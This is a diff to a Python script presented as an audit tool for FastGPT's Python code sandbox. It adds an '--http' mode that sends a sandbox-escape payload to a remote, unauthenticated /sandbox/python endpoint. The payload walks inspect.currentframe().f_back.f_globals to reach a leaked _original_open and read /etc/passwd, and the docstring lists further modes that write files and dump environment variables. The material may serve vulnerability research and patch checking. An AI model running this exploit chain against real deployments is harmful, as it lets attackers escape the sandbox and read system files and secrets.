@@ -5,16 +5,18 @@ fastgpt-sandbox-audit.py — FastGPT Python 沙箱逃逸链审计工具
 适用版本: v4.14.7 / v4.14.8 / main
 检测链: inspect 黑名单遗漏 -> f_back.f_globals 属性表遗漏 -> _original_open/_original_import 引用泄露
 用法:
-  python3 fastgpt-sandbox-audit.py --check     # 静态检测 worker.py 防护配置
-  python3 fastgpt-sandbox-audit.py --exploit   # 对真实 worker.py 跑完整逃逸链(读 /etc/passwd + 写文件)
-  python3 fastgpt-sandbox-audit.py --dump      # 导出环境变量(前 20 个 key)
-  python3 fastgpt-sandbox-audit.py --worker /path/to/worker.py  # 指定 worker 路径(默认 ./worker.py)
+  python3 fastgpt-sandbox-audit.py --check                     # 静态检测 worker.py 防护配置
+  python3 fastgpt-sandbox-audit.py --exploit                   # 对真实 worker.py 跑完整逃逸链(读 /etc/passwd + 写文件)
+  python3 fastgpt-sandbox-audit.py --dump                      # 导出环境变量(前 20 个 key)
+  python3 fastgpt-sandbox-audit.py --http http://sandbox:3000  # 通过 HTTP API 对远程 sandbox 打逃逸链(默认无认证)
+  python3 fastgpt-sandbox-audit.py --worker /path/to/worker.py # 指定 worker 路径(默认 ./worker.py)
 """
 import json
 import os
 import re
 import subprocess
 import sys
+import urllib.request
 
 WORKER_PATH = "./worker.py"
 TIMEOUT_MS = 15000
@@ -29,6 +31,8 @@ def parse_args():
         mode = "exploit"
     elif "--dump" in args:
         mode = "dump"
+    elif "--http" in args:
+        mode = "http"
     if "--worker" in args:
         idx = args.index("--worker")
         if idx + 1 < len(args):
@@ -147,6 +151,40 @@ def main(v):
     return 0
 
 
+def http_exploit(base_url):
+    """通过 sandbox HTTP API 打逃逸链（POST /sandbox/python，默认无认证）"""
+    if not base_url.startswith("http"):
+        base_url = "http://" + base_url
+    url = base_url.rstrip("/") + "/sandbox/python"
+    payload = """
+import inspect
+g = inspect.currentframe().f_back.f_globals
+f = g['_original_open']('/etc/passwd')
+data = f.read()
+f.close()
+def main(v):
+    return data[:200]
+"""
+    body = json.dumps({"code": payload, "variables": {}, "timeoutMs": TIMEOUT_MS}).encode()
+    req = urllib.request.Request(url, data=body, headers={"Content-Type": "application/json"})
+    print(f"=== fastgpt-sandbox-audit: HTTP 逃逸链验证 ({url}) ===")
+    try:
+        with urllib.request.urlopen(req, timeout=TIMEOUT_MS / 1000 + 5) as resp:
+            raw = resp.read().decode()
+        try:
+            d = json.loads(raw)
+            if d.get("success"):
+                print("SUCCESS:", str(d["data"].get("codeReturn"))[:200])
+            else:
+                print("FAILED:", d.get("message"))
+        except Exception:
+            print("RAW:", raw[:300])
+    except Exception as e:
+        print("HTTP ERROR:", e)
+        return 1
+    return 0
+
+
 if __name__ == "__main__":
     mode = parse_args()
     if mode == "check":
@@ -155,6 +193,11 @@ if __name__ == "__main__":
         sys.exit(exploit())
     elif mode == "dump":
         sys.exit(dump_env())
+    elif mode == "http":
+        args = sys.argv[1:]
+        idx = args.index("--http")
+        base = args[idx + 1] if idx + 1 < len(args) else "http://localhost:3000"
+        sys.exit(http_exploit(base))
     else:
         print(__doc__)
         sys.exit(1)
